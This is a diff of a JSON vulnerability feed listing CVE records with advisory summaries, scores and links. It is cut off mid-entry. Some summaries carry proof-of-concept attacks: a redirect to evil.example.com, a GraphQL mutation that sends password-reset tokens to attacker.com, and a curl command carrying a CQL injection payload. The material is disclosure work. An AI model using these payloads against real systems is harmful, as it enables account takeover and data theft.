+        "http://archives.neohapsis.com/archives/bugtraq/1998_4/0764.html",
+        "http://archives.neohapsis.com/archives/bugtraq/1999_1/0056.html"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-107396",
+      "summary": "### Impact\nThere is a Cross-Site-Scripting vulnerability in fields that allow entering custom URLs.\n\n### Patches\nYou should to update to [Indico 3.3.13](https://github.com/indico/indico/releases/tag/v3.3.13) as soon as possible.\nSee [the docs](https://docs.getindico.io/en/stable/installation/upgrade/) for instructions on how to update.\n\n### Workarounds\n- Set `CSP_ENABLED = True` in `indico.conf` - **this is recommended regardless of updating**.\n- Only let trustworthy users manage events or create content (including material uploads which speakers can typically do as well) on Indico.\n\n### For more information\nIf you have any questions or comments about this advisory:\n\n- Open a thread in [our forum](https://talk.getindico.io/)\n- Email us privately at [indico-team@cern.ch](mailto:indico-team@cern.ch)",
+      "cvssScore": 5.4,
+      "severity": "Medium",
+      "published": "2026-10-08",
+      "modified": "2026-10-08",
+      "cwe": {
+        "cwe_id": "CWE-692",
+        "name": "Incomplete Denylist to Cross-Site Scripting"
+      },
+      "references": [
+        "https://github.com/indico/indico/security/advisories/GHSA-c4wc-ggrj-jg9v",
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-107396",
+        "https://github.com/indico/indico/pull/7619",
+        "https://github.com/indico/indico/commit/d4c8c7127176efa4cb53c64119ca8ee2b551be18",
+        "https://github.com/indico/indico/releases/tag/v3.3.13"
+      ],
+      "vulnerableProducts": [
+        "indico pip"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-107725",
+      "summary": "### Impact\n\nMissing authorization checks in the [Predicates API](https://docs.hazelcast.com/hazelcast/5.7/query/predicate-overview) may allow a malicious client to execute arbitrary code on a Hazelcast member.\n\n### Patches\n\nEnterprise customers should upgrade to a fixed version of Hazelcast Enterprise Edition:\n * 5.7.0\n * 5.6.1\n * 5.5.10\n * 5.4.5\n \nCustomers with extended support contracts should contact Hazelcast Support for information on patches for older versions.\n\nCommunity Edition users should upgrade to version 5.7.0.\n\n### Workarounds\nNone - customers are advised to upgrade to a fixed version as soon as possible.",
+      "cvssScore": 8.7,
+      "severity": "High",
+      "published": "2026-10-08",
+      "modified": "2026-10-08",
+      "cwe": {
+        "cwe_id": "CWE-862",
+        "name": "Missing Authorization"
+      },
+      "references": [
+        "https://github.com/hazelcast/hazelcast/security/advisories/GHSA-w294-6q5q-53p8",
+        "https://github.com/hazelcast/hazelcast/commit/5d68f4828e2a914398a39f12fe11cafd335cefe0",
+        "https://docs.hazelcast.com/hazelcast/5.7/release-notes/community",
+        "https://docs.hazelcast.com/hazelcast/5.7/release-notes/releases",
+        "https://github.com/advisories/GHSA-w294-6q5q-53p8"
+      ],
+      "vulnerableProducts": [
+        "com.hazelcast:hazelcast maven"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-107718",
+      "summary": "Route parameters are inserted into generated URLs without URI encoding.\n\nWhen an application passes untrusted input to a route whose first path segment is dynamic, a value beginning with / can produce a scheme-relative URL. For example:\n\n```ts\nrouter.get('/:page', handler).as('pages.show')\n\nresponse.redirect().toRoute('pages.show', {\n  page: '/evil.example.com',\n})\n```\n\nThis generates the following redirect:\n\n```http\nLocation: //evil.example.com\n```\n\nBrowsers interpret this value as an external URL and redirect the user to `https://evil.example.com`.\n\n## Details\n\nThe shared `createURL()` helper is used by route URL builders, including `Router.makeUrl()` and `Response.redirect().toRoute()`.\n\nRoute parameter values were appended without encoding:\n\n```ts\nif (isDefined) {\n  uriSegments.push(`${value}${token.end}`)\n}\n```\n\nWildcard parameters had the same behavior:\n\n```ts\nuriSegments.push(`${values.join('/')}${token.end}`)\n```\n\n**The issue does not affect APIs that intentionally accept complete redirect URLs. Exploitation requires an application to pass attacker-controlled data as a route parameter and use the generated URL as a redirect destination.**\n\n## Impact\n\nAn attacker may craft a link on a trusted application domain that redirects a victim to an attacker-controlled website.\n\nThis can facilitate phishing and may be chained with authentication or OAuth flows that rely on trusted redirect destinations.\n\nApplications are affected when they:\n- define a route whose first path segment is dynamic; and\n- pass request-derived data to that segment when generating a redirect URL.\n\n## Patches\n\nRoute parameter values are now encoded using `encodeURIComponent`.\n\nWildcard values are encoded individually before being joined with `/`, preserving their intended segment separators:\n\n```ts\nif (isDefined) {\n  uriSegments.push(`${encodeURIComponent(String(value))}${token.end}`)\n}\n```\n\n```ts\nuriSegments.push(\n  `${values.map((value) => encodeURIComponent(String(value))).join('/')}${token.end}`\n)\n```\n\nWith the fix, `/evil.example.com` becomes:\n\n```\n/%2Fevil.example.com\n```\n\nFixes targeting v6 and v7 have been published below.\n- https://github.com/adonisjs/http-server/releases/tag/v8.2.3\n- https://github.com/adonisjs/http-server/releases/tag/v9.3.0",
+      "cvssScore": 6.1,
+      "severity": "Medium",
+      "published": "2026-10-08",
+      "modified": "2026-10-08",
+      "cwe": {
+        "cwe_id": "CWE-601",
+        "name": "URL Redirection to Untrusted Site ('Open Redirect')"
+      },
+      "references": [
+        "https://github.com/adonisjs/http-server/security/advisories/GHSA-2m6q-8v3h-jqww",
+        "https://github.com/adonisjs/http-server/commit/4548a0631ce2ef1618f04c7b41465be42cad2f7d",
+        "https://github.com/adonisjs/http-server/commit/ab607a2958327b6f0019d38f26081e431768877a",
+        "https://github.com/adonisjs/http-server/releases/tag/v8.2.3",
+        "https://github.com/adonisjs/http-server/releases/tag/v9.3.0"
+      ],
+      "vulnerableProducts": [
+        "@adonisjs/http-server npm"
+      ],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-109564",
+      "summary": "LearnHouse before 1.4.0 contains a missing authorization vulnerability in POST /api/v1/playgrounds/{uuid}/duplicate that skips the read-access and draft checks enforced by get_playground. Authenticated users with playground creation rights, such as Instructors, who know a RESTRICTED or unpublished playground UUID can copy its html_content and republish it publicly.",
+      "cvssScore": 3.1,
+      "severity": "Low",
+      "published": "2026-10-12",
+      "modified": null,
+      "cwe": "CWE-862",
+      "references": [
+        "https://github.com/learnhouse/learnhouse",
+        "https://github.com/learnhouse/learnhouse/commit/9a1319185a596ea9b40651dbfd96f05195c0be37",
+        "https://github.com/learnhouse/learnhouse/pull/1120",
+        "https://www.vulncheck.com/advisories/learnhouse-before-1.4.0-missing-authorization-via-playground-duplicate-endpoint"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-97028",
+      "summary": "Rejected reason: Maintainers determined it is not a vulnerability.",
       "cvssScore": null,
       "severity": "Unknown",
-      "published": "2026-12-09",
-      "modified": "2026-12-09",
+      "published": "2026-10-27",
+      "modified": null,
       "cwe": null,
-      "references": [
-        "https://www.drupal.org/sa-contrib-2026-0392"
-      ],
-      "vulnerableProducts": [
-        "drupal/publishcontent Packagist:https://packages.drupal.org/8"
-      ],
+      "references": [],
+      "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-146404",
-      "summary": "Hi,\n\nI found that 6 endpoints in Authorizer accept a user-controlled `redirect_uri` and append sensitive tokens to it without validating the URL against `AllowedOrigins`. The OAuth `/app` handler validates redirect_uri at `http_handlers/app.go:46`, but the GraphQL mutations and verify_email handler skip validation entirely. An attacker can steal password reset tokens, magic link tokens, and full auth sessions (access_token + id_token + refresh_token) by pointing redirect_uri to their server. Verified against HEAD (commit 73679fa).\n\n## Affected Endpoints\n\n1. **ForgotPassword** (`internal/graphql/forgot_password.go:76-77`) - password reset tokens\n2. **MagicLinkLogin** (`internal/graphql/magic_link_login.go:150-151`) - magic link auth tokens\n3. **Signup** (`internal/graphql/signup.go:211-212`) - email verification tokens\n4. **InviteMembers** (`internal/graphql/invite_members.go:90-91`) - invitation tokens\n5. **OAuthLoginHandler** (`internal/http_handlers/oauth_login.go:18-20`) - OAuth redirect stored in state\n6. **VerifyEmailHandler** (`internal/http_handlers/verify_email.go:27,178`) - full auth tokens (access + id + refresh)\n\n## Root Cause\n\nBecause these 6 endpoints completely lack the `validators.IsValidOrigin()` check, this vulnerability bypasses secure configurations. Even if a production administrator strictly configures `AllowedOrigins` to `[\"https://my-secure-app.com\"]`, an attacker can still steal tokens by passing `https://attacker.com` to these specific GraphQL mutations. The validation only exists in the `/app` OAuth handler, not in any of the GraphQL mutations.\n\nIn `forgot_password.go:76-77`, the user-supplied `redirect_uri` is accepted without validation:\n\n    if strings.TrimSpace(refs.StringValue(params.RedirectURI)) != \"\" {\n        redirectURI = refs.StringValue(params.RedirectURI)\n    }\n\nThe reset token is appended to this URL at `internal/utils/common.go:77`:\n\n    func GetForgotPasswordURL(token, redirectURI string) string {\n        verificationURL := redirectURI + \"?token=\" + token\n        return verificationURL\n    }\n\nCompare with the OAuth flow at `internal/http_handlers/app.go:46` which validates correctly:\n\n    if !validators.IsValidOrigin(redirectURI, h.Config.AllowedOrigins) {\n        c.JSON(400, gin.H{\"error\": \"invalid redirect url\"})\n        return\n    }\n\nThis validation is missing from all 6 endpoints listed above.\n\n## Most Severe Path: Full Token Theft via verify_email\n\nAfter a user clicks the verification link, `verify_email.go:178` generates full auth tokens and redirects to the (unvalidated) URL:\n\n    params := \"access_token=\" + authToken.AccessToken.Token +\n        \"&token_type=bearer&expires_in=\" + ... +\n        \"&id_token=\" + authToken.IDToken.Token + \"&nonce=\" + nonce\n\nThe redirect_uri is stored in the JWT claim from the original request (attacker-controlled). The attacker receives the victim's access_token, id_token, and refresh_token directly.\n\nBecause tokens are appended as URL query parameters, they are also automatically leaked to the attacker's server access logs, the victim's browser history, and any third-party analytics scripts on the attacker's page via the `Referer` header.\n\n## PoC\n\n    mutation {\n      forgot_password(params: {\n        email: \"victim@example.com\"\n        redirect_uri: \"https://attacker.com/steal\"\n      }) {\n        message\n      }\n    }\n\nThe victim receives a legitimate password reset email with the link `https://attacker.com/steal?token=<reset_token>`. Clicking the link sends the reset token to the attacker.\n\n## Impact\n\n- Account takeover via stolen password reset tokens\n- Full session theft via stolen access_token + id_token + refresh_token\n- Passwordless account compromise via stolen magic link tokens\n- No authentication required to trigger (the GraphQL mutations are public)\n- Victim only needs to click the email link from their trusted Authorizer instance\n\n## Additional Note\n\nThe default `AllowedOrigins` at `cmd/root.go:39` is `[\"*\"]`, so even the OAuth endpoint's validation is a no-op by default. Recommend changing the default to require explicit configuration.\n\nKoda Reef",
+      "id": "CVE-2026-86971",
+      "summary": "An out-of-bounds write issue was addressed with improved bounds checking. This issue is fixed in iOS 26.7.2 and iPadOS 26.7.2, iOS 27.2 and iPadOS 27.2, macOS Golden Gate 27.2, macOS Sequoia 15.8.2, macOS Tahoe 26.7.2, visionOS 27.2. Processing a maliciously crafted image may lead to unexpected app termination.",
+      "cvssScore": 6.5,
+      "severity": "Medium",
+      "published": "2026-10-26",
+      "modified": null,
+      "cwe": "CWE-787",
+      "references": [
+        "https://support.apple.com/en-us/149227",
+        "https://support.apple.com/en-us/149230",
+        "https://support.apple.com/en-us/149521",
+        "https://support.apple.com/en-us/149522",
+        "https://support.apple.com/en-us/149523"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-84496",
+      "summary": "An out-of-bounds write issue was addressed with improved bounds checking. This issue is fixed in macOS Golden Gate 27.2, macOS Tahoe 26.7.2. Mounting a maliciously crafted disk image may cause unexpected system termination or corrupt kernel memory.",
+      "cvssScore": 6.5,
+      "severity": "Medium",
+      "published": "2026-10-26",
+      "modified": null,
+      "cwe": "CWE-787",
+      "references": [
+        "https://support.apple.com/en-us/149521",
+        "https://support.apple.com/en-us/149522"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-116844",
+      "summary": "Fclairamb ftpserverlib through 0.32.4 contains a cleartext transmission vulnerability because TransferOpen checks only the transferTLS flag set by PROT, not whether the prepared data connection uses TLS. When a client sends PROT P after PASV or PORT, file contents and directory listings cross the network unencrypted, even with mandatory encryption, letting on-path attackers read or modify them.",
+      "cvssScore": 4.8,
+      "severity": "Medium",
+      "published": "2026-10-27",
+      "modified": null,
+      "cwe": "CWE-319",
+      "references": [
+        "https://github.com/fclairamb/ftpserverlib/blob/v0.32.4/client_handler.go#L720",
+        "https://github.com/fclairamb/ftpserverlib/blob/v0.32.4/handle_misc.go#L29-L31",
+        "https://github.com/fclairamb/ftpserverlib/pull/685",
+        "https://www.vulncheck.com/advisories/fclairamb-ftpserverlib-through-0.32.4-cleartext-ftpes-data-transfer-via-prot-p"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-116843",
+      "summary": "Mistral Vibe before 3.0.3 contains a remote code execution vulnerability that allows attackers to run commands by defining git filter drivers in an untrusted repository's .git/config. When started with --worktree, git worktree add applies .gitattributes and runs filter smudge, clean, or process commands before the trusted-folder check, executing attacker commands with user privileges.",
+      "cvssScore": 8.8,
+      "severity": "High",
+      "published": "2026-10-27",
+      "modified": null,
+      "cwe": "CWE-829",
+      "references": [
+        "https://github.com/mistralai/mistral-vibe/blob/v2.24.1/vibe/core/worktree.py#L303-L317",
+        "https://github.com/mistralai/mistral-vibe/commit/7bb48f213ac677f943d5c791199ed3dddf302f00",
+        "https://github.com/mistralai/mistral-vibe/issues/997",
+        "https://github.com/mistralai/mistral-vibe/releases/tag/v3.0.3",
+        "https://www.vulncheck.com/advisories/mistral-vibe-before-3.0.3-rce-via-git-filter-drivers-in-worktree-mode"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0637",
+      "summary": "The systat service is running.",
+      "cvssScore": 0,
+      "severity": "Low",
+      "published": "1999-01-01",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://www.cve.org/CVERecord?id=CVE-1999-0637",
+        "https://www.cve.org/CVERecord?id=CVE-1999-0637"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0638",
+      "summary": "The daytime service is running.",
+      "cvssScore": 0,
+      "severity": "Low",
+      "published": "1999-01-01",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://www.cve.org/CVERecord?id=CVE-1999-0638",
+        "https://www.cve.org/CVERecord?id=CVE-1999-0638"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-1999-0639",
+      "summary": "The chargen service is running.",
+      "cvssScore": 0,
+      "severity": "Low",
+      "published": "1999-01-01",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://www.cve.org/CVERecord?id=CVE-1999-0639",
+        "https://www.cve.org/CVERecord?id=CVE-1999-0639"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-60096",
+      "summary": "Rejected reason: This CVE ID has been rejected or withdrawn by its CVE Numbering Authority.",
       "cvssScore": null,
-      "severity": "High",
-      "published": "2026-04-06",
-      "modified": "2026-12-09",
+      "severity": "Unknown",
+      "published": "2026-09-25",
+      "modified": "2026-09-25",
       "cwe": null,
       "references": [
-        "https://github.com/authorizerdev/authorizer/security/advisories/GHSA-x3f4-v83f-7wp2",
-        "https://github.com/authorizerdev/authorizer/pull/502",
-        "https://github.com/authorizerdev/authorizer/commit/6d9bef1aaba3f867f8c769b93eb7fc80e4e7b0a2",
-        "https://github.com/authorizerdev/authorizer",
-        "https://github.com/authorizerdev/authorizer/releases/tag/2.0.1"
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-60096"
       ],
-      "vulnerableProducts": [
-        "github.com/authorizerdev/authorizer Go"
-      ],
+      "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-145480",
-      "summary": "## Vulnerability Details\n\n**CWE:** CWE-943 - Improper Neutralization of Special Elements in Data Query Logic\n\nAll 66+ CQL queries in `internal/storage/db/cassandradb/` use `fmt.Sprintf` to interpolate user-controlled values directly into CQL query strings without parameterization.\n\nUnauthenticated endpoints (`signup`, `login`, `forgot_password`, `magic_link_login`) pass user input directly into CQL query strings.\n\n**Note:** This advisory covers the Cassandra CQL injection only. The Couchbase N1QL injection is tracked in a separate advisory per CVE rule 4.2.11.\n\n## Affected Code Pattern\n\n```go\n// Before (VULNERABLE) - e.g. cassandradb/user.go\nquery := fmt.Sprintf(\"SELECT ... FROM %s WHERE email = '%s'\", table, email)\nerr := p.db.Query(query).Scan(...)\n```\n\n## Steps to Reproduce\n\n1. Deploy Authorizer <= 2.0.0 with Cassandra backend\n2. Send a signup request with a CQL injection payload in the email field:\n\n```bash\ncurl -X POST http://localhost:8080/graphql \\\n  -H 'Content-Type: application/json' \\\n  -d '{\"query\":\"mutation { signup(params: { email: \\\"test'\\\" }) { message } }\"}'\n```\n\n3. The single quote breaks out of the CQL string literal, causing a CQL parse error that leaks internal schema information\n4. Crafted payloads can manipulate query logic to bypass authentication or extract data\n\n## Affected Files (10 Cassandra files)\n\n| Package | File | Queries Fixed |\n|---------|------|--------------|\n| cassandradb | user.go | 7 |\n| cassandradb | otp.go | 4 |\n| cassandradb | session_token.go | 19 |\n| cassandradb | verification_requests.go | 4 |\n| cassandradb | authenticator.go | 3 |\n| cassandradb | email_template.go | 5 |\n| cassandradb | webhook.go | 5 |\n| cassandradb | webhook_log.go | 2 |\n| cassandradb | session.go | 1 |\n| cassandradb | env.go | 2 |\n\n## Impact\n\nAn unauthenticated attacker can inject arbitrary CQL operators through the email, phone, or token parameters on public-facing endpoints (signup, login, forgot_password, magic_link_login). This enables authentication bypass and data exfiltration from the Cassandra keyspace.\n\n## Proposed Fix\n\nUse parameterized queries:\n\n```go\n// After (FIXED)\nquery := fmt.Sprintf(\"SELECT ... FROM %s WHERE email = ?\", table)\nerr := p.db.Query(query, email).Scan(...)\n```\n\nFixed in https://github.com/authorizerdev/authorizer/pull/500 (merged 2026-03-27).",
-      "cvssScore": 6.4,
+      "id": "CVE-2026-97864",
+      "summary": "A vulnerability has been found in GibbonEdu Gibbon up to 30.0.01. The affected element is the function makeBlock of the file modules/Planner/units_add_blockAjax.php of the component Unit Planner. The manipulation of the argument gibbonUnitBlockID/mode leads to missing authentication. The attack is possible to be carried out remotely. The exploit has been disclosed to the public and may be used. Upgrading to version 31.0.00 is sufficient to fix this issue. The identifier of the patch is 07e719368eae8dfb4e22e19424ceab6074164ebc. It is recommended to upgrade the affected component.",
+      "cvssScore": 5.3,
       "severity": "Medium",
-      "published": "2026-04-06",
-      "modified": "2026-12-09",
+      "published": "2026-09-25",
+      "modified": "2026-09-25",
       "cwe": null,
       "references": [
-        "https://github.com/authorizerdev/authorizer/security/advisories/GHSA-jfwg-rxf3-p7r9",
-        "https://github.com/authorizerdev/authorizer/pull/500",
-        "https://github.com/authorizerdev/authorizer/commit/73679faa53cd215c7524d651046e402c43809786",
-        "https://github.com/authorizerdev/authorizer",
-        "https://github.com/authorizerdev/authorizer/releases/tag/2.0.1"
-      ],
-      "vulnerableProducts": [
-        "github.com/authorizerdev/authorizer Go"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-2183",
-      "summary": "phpShare.php in phpShare before 0.6 beta 3 allows remote attackers to include and execute arbitrary PHP scripts from remote servers.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.securityfocus.com/bid/5049",
-        "http://www.securityfocus.com/bid/5049"
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-97864",
+        "https://github.com/GibbonEdu/core/pull/2090",
+        "https://github.com/GibbonEdu/core/pull/2095",
+        "https://github.com/GibbonEdu/core/commit/07e719368eae8dfb4e22e19424ceab6074164ebc",
+        "https://github.com/GibbonEdu/core/compare/v31.0.00"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-2184",
-      "summary": "Digi-Net Technologies DigiChat 3.5 allows chat users to obtain the IP addresses of other chat users via a \"Showip\" parameter in the chat applet.",
-      "cvssScore": 5,
+      "id": "CVE-2026-93642",
+      "summary": "An unauthenticated sender can forge a share notification that triggers stored XSS when a signed-in Zimbra Modern recipient clicks Accept Share, allowing the attacker to access mailbox data and act as the victim.",
+      "cvssScore": 4.6,
       "severity": "Medium",
-      "published": "2002-12-31",
-      "modified": null,
+      "published": "2026-09-25",
+      "modified": "2026-09-25",
       "cwe": null,
       "references": [
-        "http://www.securityfocus.com/bid/5019",
-        "http://www.securityfocus.com/bid/5019"
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-93642",
+        "https://wiki.zimbra.com/wiki/Zimbra_Security_Advisories"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-2185",
-      "summary": "The Internet Group Management Protocol (IGMP) allows local users to cause a denial of service via an IGMP membership report to a target's Ethernet address instead of the Multicast group address, which causes the target to stop sending reports to the router and effectively disconnect the group from the network.",
-      "cvssScore": 4.9,
-      "severity": "Medium",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "ftp://patches.sgi.com/support/free/security/advisories/20020901-01-A",
-        "http://online.securityfocus.com/archive/1/276968",
-        "http://secunia.com/advisories/18510",
-        "http://secunia.com/advisories/18562",
-        "http://secunia.com/advisories/18684"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0171",
-      "summary": "Buffer overflow in SlimServe HTTPd 1.0 allows remote attackers to cause a denial of service, and possibly execute arbitrary commands, via a long GET request.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2001-05-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0505.html",
-        "http://www.securityfocus.com/bid/2318",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6028",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0505.html",
-        "http://www.securityfocus.com/bid/2318"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0173",
-      "summary": "Buffer overflow in qDecoder library 5.08 and earlier, as used in CrazyWWWBoard, CrazySearch, and other CGI programs, allows remote attackers to execute arbitrary commands via a long MIME Content-Type header.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2001-05-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0486.html",
-        "http://www.securityfocus.com/bid/2329",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6033",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0486.html",
-        "http://www.securityfocus.com/bid/2329"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0174",
-      "summary": "Buffer overflow in Trend Micro Virus Buster 2001 8.00 allows remote attackers to cause a denial of service, and possibly execute arbitrary commands, via a large \"To\" address.",
-      "cvssScore": 7.6,
-      "severity": "High",
-      "published": "2001-05-03",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0500.html",
-        "http://www.osvdb.org/6138",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6034",
-        "http://archives.neohapsis.com/archives/bugtraq/2001-01/0500.html",
-        "http://www.osvdb.org/6138"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2001-0179",
-      "summary": "Allaire JRun 3.0 allows remote attackers to list contents of the WEB-INF directory, and the web.xml file in the WEB-INF directory, via a malformed URL that contains a \".\"",
+      "id": "CVE-2001-0200",
+      "summary": "HSWeb 2.0 HTTP server allows remote attackers to obtain the physical path of the server via a request to the /cgi/ directory, which will list the path if directory browsing is enabled.",
       "cvssScore": 5,
       "severity": "Medium",
       "published": "2001-05-03",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.allaire.com/handlers/index.cfm?ID=19546&Method=Full",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6008",
-        "http://www.allaire.com/handlers/index.cfm?ID=19546&Method=Full",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/6008"
+        "http://archives.neohapsis.com/archives/bugtraq/2001-02/0052.html",
+        "http://www.securityfocus.com/bid/2336",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-02/0052.html",
+        "http://www.securityfocus.com/bid/2336"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-1304",
-      "summary": "Vulnerability in login in SCO UNIX 4.2 and earlier allows local users to gain root access.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1994-11-30",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://ciac.llnl.gov/ciac/bulletins/f-05.shtml",
-        "http://ciac.llnl.gov/ciac/bulletins/f-05.shtml",
-        "http://ciac.llnl.gov/ciac/bulletins/f-05.shtml",
-        "http://ciac.llnl.gov/ciac/bulletins/f-05.shtml",
-        "http://ciac.llnl.gov/ciac/bulletins/f-05.shtml"
-      ],
-      "vulnerableProducts": [
-        "unknown"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1305",
-      "summary": "Vulnerability in \"at\" program in SCO UNIX 4.2 and earlier allows local users to gain root access.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "1994-11-30",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://ciac.llnl.gov/ciac/bulletins/f-05.shtml",
-        "http://ciac.llnl.gov/ciac/bulletins/f-05.shtml",
-        "http://ciac.llnl.gov/ciac/bulletins/f-05.shtml",
-        "http://ciac.llnl.gov/ciac/bulletins/f-05.shtml",
-        "http://ciac.llnl.gov/ciac/bulletins/f-05.shtml"
-      ],
-      "vulnerableProducts": [
-        "unknown"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-0137",
-      "summary": "SNMP daemon in the DX200 based network element for Nokia Serving GPRS support node (SGSN) allows remote attackers to read SNMP options via arbitrary community strings.",
+      "id": "CVE-2001-0202",
+      "summary": "Picserver web server allows remote attackers to read arbitrary files via a .. (dot dot) attack in an HTTP GET request.",
       "cvssScore": 5,
       "severity": "Medium",
-      "published": "2003-03-18",
+      "published": "2001-05-03",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://secunia.com/advisories/8301",
-        "http://www.atstake.com/research/advisories/2003/a031303-2.txt",
-        "http://secunia.com/advisories/8301",
-        "http://www.atstake.com/research/advisories/2003/a031303-2.txt"
+        "http://archives.neohapsis.com/archives/bugtraq/2001-02/0073.html",
+        "http://www.securityfocus.com/bid/2339",
+        "http://archives.neohapsis.com/archives/bugtraq/2001-02/0073.html",
+        "http://www.securityfocus.com/bid/2339"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0143",
-      "summary": "The pop_msg function in qpopper 4.0.x before 4.0.5fc2 does not null terminate a message buffer after a call to Qvsnprintf, which could allow authenticated users to execute arbitrary code via a buffer overflow in a mdef command with a long macro name.",
-      "cvssScore": 10,
-      "severity": "Critical",
-      "published": "2003-03-18",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=104739841223916&w=2",
-        "http://marc.info/?l=bugtraq&m=104748775900481&w=2",
-        "http://marc.info/?l=bugtraq&m=104768137314397&w=2",
-        "http://marc.info/?l=bugtraq&m=104792541215354&w=2",
-        "http://www.debian.org/security/2003/dsa-259"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-83614",
-      "summary": "## Summary\n\n`xmldom`'s malformed-input **error-recovery path** has two quadratic-time (O(n²)) behaviors that a\nsingle crafted input triggers together, so a tiny, highly compressible document (tens of KB) stalls\nthe Node.js event loop for multiple seconds. It is reachable from `DOMParser.parseFromString` under\n**default options** — i.e. from unauthenticated, network-delivered XML — making this an unauthenticated\ndenial of service. One of the two behaviors, the `normalize()` adjacent-text merge, is **additionally\nreachable programmatically** — via a plain `normalize()` call on a DOM built with adjacent text nodes,\nindependent of the parser — so its fix must live in `normalize()`, not only in a parser bound.\n\n## Details\n\n### Finding A — `parseElementStartPart` quadratic re-scan\n\nA `<` character is not a delimiter in any tag-parsing state, so `parseElementStartPart` scans\nforward character-by-character over any embedded `<` until it reaches the next `>` (or end of\ninput), then validates the accumulated slice as a tag name and throws `invalid tagName:` on failure.\nThe main loop catches this, reports an `error`, sets `end = -1`, and recovers by advancing a single\ncharacter (`appendText(Math.max(tagStart, start) + 1)`). With a long run of `<` and a distant `>`,\neach of the O(n) recovery retries performs an O(n) scan plus an O(n) anchored regex validation over\nthe growing candidate ⇒ **O(n²)**.\n\nCode (0.9.x, `bb7a085dc5ba1eea3212388509b97bb4b4af32b9`):\n\n- `parseElementStartPart` character scan — https://github.com/xmldom/xmldom/blob/bb7a085dc5ba1eea3212388509b97bb4b4af32b9/lib/sax.js#L263-L461\n- tag-name validation (`setTagName` → throws `invalid tagName`) — https://github.com/xmldom/xmldom/blob/bb7a085dc5ba1eea3212388509b97bb4b4af32b9/lib/sax.js#L886-L891\n- main-loop `catch` → `error` + `end = -1` — https://github.com/xmldom/xmldom/blob/bb7a085dc5ba1eea3212388509b97bb4b4af32b9/lib/sax.js#L234-L242\n- single-character recovery fallback — https://github.com/xmldom/xmldom/blob/bb7a085dc5ba1eea3212388509b97bb4b4af32b9/lib/sax.js#L247\n\nCode (0.8.x, `e5c14802592685bb872c042c54c3f73758875c85`):\n\n- `parseElementStartPart` — https://github.com/xmldom/xmldom/blob/e5c14802592685bb872c042c54c3f73758875c85/lib/sax.js#L227\n- `catch` → `error` + `end = -1` — https://github.com/xmldom/xmldom/blob/e5c14802592685bb872c042c54c3f73758875c85/lib/sax.js#L202-L208\n- recovery fallback — 